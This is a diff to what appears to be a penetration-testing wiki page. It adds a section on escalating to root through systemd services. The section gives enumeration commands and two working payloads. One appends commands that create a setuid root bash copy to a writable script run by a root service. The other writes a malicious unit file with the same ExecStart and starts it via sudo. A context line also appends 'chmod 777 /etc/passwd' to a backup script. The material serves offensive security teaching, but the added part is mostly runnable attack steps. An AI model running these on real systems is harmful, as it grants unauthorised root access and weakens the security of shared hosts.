@@ -167,6 +167,40 @@ echo 'chmod 777 /etc/passwd' >> /usr/local/bin/backup.sh
 
 - Use least privilege principles for running services if possible.
 
+## Enumeration and exploitation for escalation
+
+Two exploitable conditions: a **writable script** a root service's `ExecStart` runs, or a **writable unit file** whose `ExecStart` you can point at your own payload.
+
+```bash
+# root-owned services and the binaries they run
+systemctl list-units --type=service --state=running
+grep -R "ExecStart" /etc/systemd/system /lib/systemd/system 2>/dev/null
+
+# writable unit files or the scripts they call
+find /etc/systemd/system /lib/systemd/system -writable -type f 2>/dev/null
+```
+
+**Writable ExecStart script** — append a payload and wait for the timer/next start:
+
+```bash
+echo 'cp /bin/bash /tmp/rootbash; chmod 4755 /tmp/rootbash' >> /usr/local/bin/backup.sh
+# on trigger: /tmp/rootbash -p  -> root
+```
+
+**Writable `.service`** — set `ExecStart` to your command, then (if you can start it, e.g. via a sudo rule) run it:
+
+```ini
+[Service]
+ExecStart=/bin/bash -c 'cp /bin/bash /tmp/rootbash; chmod 4755 /tmp/rootbash'
+```
+
+```bash
+systemctl daemon-reload && sudo systemctl start evil.service
+```
+
+If sudo permits `systemctl`/`systemd-run`, you can execute as root directly — see [At and Systemd Run Jobs](At-and-Systemd-Run-Jobs.md).
+
+
 ## Related
 - [Cron (File Overwrite)](Cron-(File-Overwrite).md) — analogous scheduled-task escalation
 - [Cron logs](Cron-logs.md) — discover scheduled jobs
